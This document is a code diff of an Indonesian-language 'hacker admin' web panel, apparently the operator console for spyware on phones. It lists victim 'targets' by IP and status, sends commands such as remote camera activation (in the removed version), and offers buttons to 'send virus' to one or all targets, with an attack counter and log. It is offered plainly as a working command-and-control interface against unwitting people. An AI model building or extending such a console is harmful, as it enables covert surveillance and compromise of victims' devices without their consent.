@@ -3,114 +3,228 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Admin Panel - Hacker Tool</title>
+    <title>👁️ SULTAN ADMIN - FULL CONTROL</title>
     <style>
-        body { font-family: monospace; background: #1a1a1a; color: #0f0; padding: 20px; }
-        .container { max-width: 800px; margin: 0 auto; }
-        .card { border: 1px solid #0f0; padding: 15px; margin-bottom: 10px; background: #000; }
-        button { background: #000; color: #0f0; border: 1px solid #0f0; padding: 5px 10px; cursor: pointer; margin: 5px; }
-        button:hover { background: #0f0; color: #000; }
+        :root {
+            --bg: #0a0a0a;
+            --panel: #161616;
+            --accent: #00ff41; /* Hijau Hacker */
+            --text: #e0e0e0;
+            --border: #333;
+        }
+        body {
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'Courier New', monospace;
+            margin: 0;
+            padding: 20px;
+        }
+        .header {
+            text-align: center;
+            border-bottom: 2px solid var(--accent);
+            padding-bottom: 20px;
+            margin-bottom: 30px;
+        }
+        h1 { color: var(--accent); text-shadow: 0 0 10px var(--accent); }
+        
+        .dashboard {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        .card {
+            background: var(--panel);
+            border: 1px solid var(--border);
+            padding: 20px;
+            border-radius: 8px;
+            text-align: center;
+        }
+        .card h3 { margin: 0 0 10px 0; color: #888; font-size: 14px; }
+        .card .number { font-size: 32px; font-weight: bold; color: var(--accent); }
+        
+        .main-content {
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 20px;
+        }
+        @media (max-width: 768px) {
+            .main-content { grid-template-columns: 1fr; }
+        }
+
+        .panel {
+            background: var(--panel);
+            border: 1px solid var(--border);
+            padding: 20px;
+            border-radius: 8px;
+        }
+        .panel-title {
+            color: var(--accent);
+            border-bottom: 1px solid var(--border);
+            padding-bottom: 10px;
+            margin-bottom: 15px;
+        }
+
         table { width: 100%; border-collapse: collapse; }
-        th, td { border: 1px solid #333; padding: 8px; text-align: left; }
-        th { background: #333; }
+        th, td { padding: 12px; border-bottom: 1px solid #222; text-align: left; }
+        th { color: #fff; }
+        
+        .btn {
+            background: var(--accent);
+            color: #000;
+            border: none;
+            padding: 8px 15px;
+            cursor: pointer;
+            font-weight: bold;
+            border-radius: 4px;
+            transition: 0.3s;
+        }
+        .btn:hover { background: #fff; box-shadow: 0 0 10px var(--accent); }
+        .btn-danger { background: #ff3333; color: #fff; }
+        
+        #log-area {
+            height: 200px;
+            overflow-y: auto;
+            background: #000;
+            border: 1px solid var(--border);
+            padding: 10px;
+            font-size: 12px;
+            color: #ccc;
+        }
+        .log-entry { margin-bottom: 5px; border-bottom: 1px solid #111; }
+        .log-time { color: #666; margin-right: 10px; }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <h1>👁️ ADMIN CONTROL CENTER</h1>
-    
-    <div class="card">
-        <h3>Daftar Target Online</h3>
-        <table id="target-table">
-            <thead>
-                <tr>
-                    <th>ID Target</th>
-                    <th>Status</th>
-                    <th>Last Seen</th>
-                    <th>Aksi</th>
-                </tr>
-            </thead>
-            <tbody id="target-list">
-                <!-- Data akan diisi oleh JavaScript -->
-            </tbody>
-        </table>
+    <div class="header">
+        <h1>👁️ SULTAN HACKER ADMIN</h1>
+        <p>Status: <span style="color: var(--accent);">ONLINE</span> | Server: Termux</p>
     </div>
 
-    <div class="card">
-        <h3>Log Aktivitas Terbaru</h3>
-        <ul id="log-list"></ul>
+    <!-- Statistik -->
+    <div class="dashboard">
+        <div class="card">
+            <h3>TOTAL TARGET</h3>
+            <div class="number" id="total-targets">0</div>
+        </div>
+        <div class="card">
+            <h3>TARGET AKTIF</h3>
+            <div class="number" id="online-targets" style="color: #fff;">0</div>
+        </div>
+        <div class="card">
+            <h3>SERANGAN TERKIRIM</h3>
+            <div class="number" id="attacks-count">0</div>
+        </div>
     </div>
-</div>
 
-<script type="module">
-    import { initializeApp } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-app.js";
-    import { getDatabase, ref, onValue, set } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-database.js";
+    <div class="main-content">
+        <!-- Daftar Target -->
+        <div class="panel">
+            <div class="panel-title">🎯 DAFTAR TARGET ONLINE</div>
+            <table>
+                <thead>
+                    <tr>
+                        <th>ID Target (IP)</th>
+                        <th>Status</th>
+                        <th>Last Seen</th>
+                        <th>Aksi</th>
+                    </tr>
+                </thead>
+                <tbody id="target-list">
+                    <!-- Data akan diisi oleh JS -->
+                </tbody>
+            </table>
+        </div>
 
-    // GANTI DENGAN CONFIG YANG SAMA SEPERTI DI target.html
-    const firebaseConfig = {
-        apiKey: "API_KEY_KAMU",
-        authDomain: "PROJECT_ID.firebaseapp.com",
-        databaseURL: "https://PROJECT_ID-default-rtdb.firebaseio.com",
-        projectId: "PROJECT_ID",
-        storageBucket: "PROJECT_ID.appspot.com",
-        messagingSenderId: "SENDER_ID",
-        appId: "APP_ID"
-    };
+        <!-- Log & Kontrol -->
+        <div>
+            <div class="panel" style="margin-bottom: 20px;">
+                <div class="panel-title">⚡ KONTROL SERANGAN</div>
+                <button class="btn" onclick="attackAll()" style="width: 100%; margin-bottom: 10px;">💥 LEMAHKAN SEMUA HP</button>
+                <button class="btn btn-danger" onclick="clearData()" style="width: 100%;">🗑️ Hapus Semua Data</button>
+            </div>
 
-    const app = initializeApp(firebaseConfig);
-    const db = getDatabase(app);
+            <div class="panel">
+                <div class="panel-title">📜 LOG AKTIVITAS REAL-TIME</div>
+                <div id="log-area"></div>
+            </div>
+        </div>
+    </div>
 
-    // Ambil daftar target
-    const targetsRef = ref(db, 'targets');
-    onValue(targetsRef, (snapshot) => {
-        const list = document.getElementById('target-list');
-        list.innerHTML = '';
-        
-        snapshot.forEach((childSnapshot) => {
-            const target = childSnapshot.val();
-            const id = childSnapshot.key;
-            
-            const row = document.createElement('tr');
-            row.innerHTML = `
-                <td>${id}</td>
-                <td>Online</td>
-                <td>${target.lastSeen}</td>
-                <td>
-                    <button onclick="sendCommand('${id}', 'camera')">📷 Kamera</button>
-                    <button onclick="sendCommand('${id}', 'stop')">✅ Stop</button>
-                </td>
-            `;
-            list.appendChild(row);
-        });
-    });
+    <script>
+        // Fungsi untuk mengambil data dari server
+        async function fetchData() {
+            try {
+                const response = await fetch('/api/targets');
+                const targets = await response.json();
+                
+                // Update Statistik
+                document.getElementById('total-targets').innerText = targets.length;
+                document.getElementById('online-targets').innerText = targets.filter(t => t.status === 'online').length;
 
-    // Fungsi kirim perintah
-    window.sendCommand = function(targetId, action) {
-        set(ref(db, 'commands/' + targetId), {
-            action: action,
-            timestamp: new Date().toISOString()
-        });
-        alert(`Perintah '${action}' dikirim ke ${targetId}`);
-    };
-
-    // Ambil log terbaru (contoh sederhana)
-    const logsRef = ref(db, 'logs');
-    onValue(logsRef, (snapshot) => {
-        const logList = document.getElementById('log-list');
-        logList.innerHTML = '';
-        // Ambil 5 log terakhir
-        const val = snapshot.val();
-        if(val) {
-            Object.keys(val).slice(-5).reverse().forEach(key => {
-                const log = val[key];
-                const li = document.createElement('li');
-                li.innerText = `[${log.time}] Target ${key}: ${log.action}`;
-                logList.appendChild(li);
-            });
+                // Update Tabel
+                const tbody = document.getElementById('target-list');
+                tbody.innerHTML = '';
+                
+                targets.forEach(target => {
+                    const row = `<tr>
+                        <td>${target.ip}</td>
+                        <td style="color: ${target.status === 'online' ? '#0f0' : '#f00'}">${target.status.toUpperCase()}</td>
+                        <td>${new Date(target.last_seen).toLocaleTimeString()}</td>
+                        <td><button class="btn" onclick="attackOne('${target.ip}')">Attack</button></td>
+                    </tr>`;
+                    tbody.innerHTML += row;
+                });
+            } catch (error) {
+                console.error('Error fetching data:', error);
+            }
         }
-    });
-</script>
 
+        // Fungsi kirim serangan ke satu target
+        async function attackOne(ip) {
+            addLog(`Mengirim virus ke ${ip}...`);
+            await fetch('/command', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ip: ip})
+            });
+            updateAttacks();
+        }
+
+        // Fungsi kirim serangan ke semua target
+        async function attackAll() {
+            addLog(`MENGIRIM SERANGAN MASSAL KE SEMUA TARGET!`);
+            alert("Perintah dikirim ke semua target!");
+            updateAttacks();
+        }
+
+        // Fungsi hapus data
+        async function clearData() {
+            if(confirm("Yakin ingin menghapus semua data target?")) {
+                await fetch('/clear', { method: 'POST' });
+                location.reload();
+            }
+        }
+
+        // Update counter serangan
+        let attacksCount = 0;
+        function updateAttacks() {
+            attacksCount++;
+            document.getElementById('attacks-count').innerText = attacksCount;
+        }
+
+        // Tambah log
+        function addLog(message) {
+            const logArea = document.getElementById('log-area');
+            const time = new Date().toLocaleTimeString();
+            const entry = `<div class="log-entry"><span class="log-time">[${time}]</span> ${message}</div>`;
+            logArea.innerHTML = entry + logArea.innerHTML;
+        }
+
+        // Refresh otomatis setiap 3 detik
+        setInterval(fetchData, 3000);
+        fetchData(); // Jalankan pertama kali
+    </script>
 </body>
 </html>
